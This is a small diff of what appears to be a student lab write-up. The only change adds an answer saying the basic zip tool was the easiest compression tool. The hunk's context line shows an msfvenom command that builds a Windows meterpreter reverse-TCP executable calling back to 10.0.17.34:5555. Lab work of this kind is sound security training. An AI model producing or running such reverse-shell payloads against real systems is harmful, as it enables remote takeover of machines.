@@ -394,7 +394,7 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 <img width="741" height="591" alt="image" src="https://github.com/user-attachments/assets/a2f7389a-1e1c-47bc-a9b8-4d8abc481f98" />
 
 <h3> Which compression tool was easiest to use? </h3>
-
+The easiest compression tool to use, for me, was the basic zip tool
 
 
 
